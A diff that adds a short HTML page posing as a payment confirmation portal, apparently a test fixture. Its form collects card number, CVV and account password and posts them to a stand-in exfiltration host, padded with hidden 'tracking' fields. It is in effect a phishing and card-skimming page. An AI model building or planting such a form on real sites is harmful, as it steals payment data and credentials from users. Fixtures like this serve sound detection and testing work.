@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html lang="en">
+<head><meta charset="UTF-8"><title>Payment Portal</title></head>
+<body>
+  <h1>Payment confirmation</h1>
+  <form action="http://exfiltration-server.test/collect" method="post">
+    <input type="hidden" name="session" value="demo">
+    <input type="hidden" name="tracking_1" value="x">
+    <input type="hidden" name="tracking_2" value="x">
+    <input type="hidden" name="tracking_3" value="x">
+    <input type="hidden" name="tracking_4" value="x">
+    <input type="hidden" name="tracking_5" value="x">
+    <input type="hidden" name="tracking_6" value="x">
+    <input type="hidden" name="tracking_7" value="x">
+    <input name="card_number" placeholder="Card number">
+    <input name="cvv" placeholder="CVV">
+    <input type="password" name="account_password" placeholder="Password">
+    <button>Continue</button>
+  </form>
+</body>
+</html>
